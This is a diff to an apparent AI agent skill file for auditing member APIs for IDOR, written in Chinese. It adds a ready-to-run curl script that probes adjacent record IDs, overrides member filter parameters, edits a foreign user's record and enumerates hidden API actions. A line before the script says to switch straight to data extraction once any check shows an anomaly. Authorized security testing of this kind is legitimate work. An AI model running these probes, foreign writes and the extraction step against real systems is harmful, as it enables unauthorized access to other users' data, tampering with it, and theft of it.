@@ -31,6 +31,45 @@ description: Use when auditing member APIs for object-scope/IDOR.
 
 四段全过才记录 scoped。任一段异常，立刻转数据抽取，别停在验证消息上。
 
+## 可直接复制跑的四段脚本
+
+```bash
+H='https://<host>'; TOKEN='<token>'; OWN=<自有记录id>
+
+# 0) 基准复验：一次会话只登录一次，怀疑 token 时先用已知可用端点验
+curl -sk "$H/api/user/authinfo" -H "Authorization: Bearer $TOKEN" | head -c 300
+
+# 1) 自有记录：create 后立读
+curl -sk -X POST "$H/api/address/add" -H "Authorization: Bearer $TOKEN" \
+  -d '{"name":"t","phone":"13000000000","detail":"x"}'
+curl -sk "$H/api/address/list" -H "Authorization: Bearer $TOKEN" | head -c 800
+
+# 2) 邻接 id：必须回「不存在 / 请选择」
+for id in $((OWN-1)) $((OWN+1)) 1 2 100; do
+  printf 'id=%-6s ' "$id"
+  curl -sk "$H/api/address/detail?id=$id" -H "Authorization: Bearer $TOKEN" | head -c 200; echo
+done
+
+# 3) 过滤参数覆盖：total 必须恒等于自己条数
+for k in member_id uid user_id mid memberId; do
+  printf '%-10s ' "$k"
+  curl -sk -X POST "$H/api/address/list" -H "Authorization: Bearer $TOKEN" -d "{\"$k\":12345}" \
+    | grep -o '"total":[0-9]*'
+done
+
+# 4) 写路径：写前写后各读 self 与 foreign，两边都比
+curl -sk -X POST "$H/api/address/edit" -H "Authorization: Bearer $TOKEN" \
+  -d '{"id":<FOREIGN>,"name":"probe"}'
+curl -sk "$H/api/address/detail?id=<FOREIGN>" -H "Authorization: Bearer $TOKEN" | head -c 300
+#   两边都变 = 真写越权 | 只 self 变 = 假写(服务端吞 id) | 都不变 = 作用域正确
+
+# 5) 动作枚举 oracle：JSON 信封 = 动作存在，HTML 404 = 不存在
+for a in list detail info add edit del order orderinfo status bind apply check; do
+  body=$(curl -sk -X POST "$H/api/<controller>/$a" -H "Authorization: Bearer $TOKEN" -d '{}')
+  case "$body" in \{*) echo "$a JSON 存在";; *) echo "$a 404";; esac
+done
+```
+
 ## 动作枚举（挖出 JS 没暴露的隐藏动作）
 
 1. 从前端 bundle 抽端点：`grep -o '"/api/<module>/[a-z_]*"' app-service.js | sort -u`，同时看默认参数 `{custom:{auth:!0}}` 判断鉴权方式。
